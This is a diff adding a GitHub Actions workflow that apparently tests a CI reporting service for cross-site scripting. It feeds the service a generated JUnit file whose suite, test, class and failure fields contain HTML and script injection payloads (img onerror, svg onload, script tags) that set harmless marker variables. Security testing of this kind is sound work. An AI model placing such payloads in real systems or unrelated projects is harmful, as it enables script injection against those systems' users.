@@ -1,0 +1,40 @@
+name: 'XSS804A-PIPE <img src=x onerror=window.__wf=1>'
+on:
+  workflow_dispatch:
+  push:
+    branches:
+      - 'xss804a-trigger'
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  xss:
+    name: 'XSS804A-JOB <svg/onload=window.__jn=1>'
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - uses: Mergifyio/setup-cli@v1
+        with:
+          mergify_cli_version: latest
+      - name: Run XSS payload tests
+        run: |
+          cat > junit.xml <<'XML'
+          <?xml version="1.0" encoding="UTF-8"?>
+          <testsuites>
+            <testsuite name="XSS804A-SUITE &lt;img src=x onerror=window.__su=1&gt;" tests="3" failures="2">
+              <testcase classname="XSS804A-CLASS &lt;img src=x onerror=window.__cn=1&gt;" name="XSS804A-TEST &lt;img src=x onerror=window.__tn=1&gt;" time="0.01">
+                <failure type="AssertionError &lt;img src=x onerror=window.__et=1&gt;" message="XSS804A-MSG &lt;img src=x onerror=window.__em=1&gt;">XSS804A-TRACE &lt;svg onload=window.__es=1&gt;
+          Traceback (most recent call last):
+            File "tests/test_xss804a.py", line 42, in test_xss
+              assert False
+          AssertionError: XSS804A-MSG &lt;img src=x onerror=window.__em=1&gt;
+                </failure>
+              </testcase>
+              <testcase classname="XSS804A-SCRIPT" name="XSS804A-QUOT &quot;&gt;&lt;svg/onload=window.__q=1&gt;" time="0.01">
+                <failure message="&quot;&gt;&lt;script&gt;window.__sc=1&lt;/script&gt;">&lt;script&gt;window.__sc2=1&lt;/script&gt;</failure>
+              </testcase>
+              <testcase classname="XSS804A-PASS" name="XSS804A-PASS-TEST &lt;img src=x onerror=window.__pt=1&gt;" time="0.01"/>
+            </testsuite>
+          </testsuites>
+          XML
+          mergify ci junit-process --test-exit-code 1 junit.xml
